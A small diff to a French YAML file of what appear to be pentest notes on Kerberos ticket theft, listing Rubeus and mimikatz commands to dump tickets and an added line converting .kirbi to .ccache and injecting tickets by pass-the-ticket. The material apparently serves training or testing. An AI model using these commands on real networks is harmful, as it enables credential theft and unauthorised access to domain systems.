@@ -36,4 +36,4 @@ sections:
     points:
       - "`Rubeus triage` puis `Rubeus dump /luid:0x… /nowrap`"
       - "mimikatz `kerberos::list /export`"
-      - "`ticket_converter` pour convertir `.kirbi` en `.ccache`"
+      - "`impacket-ticketConverter ticket.kirbi ticket.ccache` (ou `ticket_converter.py`), dans les deux sens ; puis `export KRB5CCNAME=ticket.ccache` ou `Rubeus ptt /ticket:ticket.kirbi`."
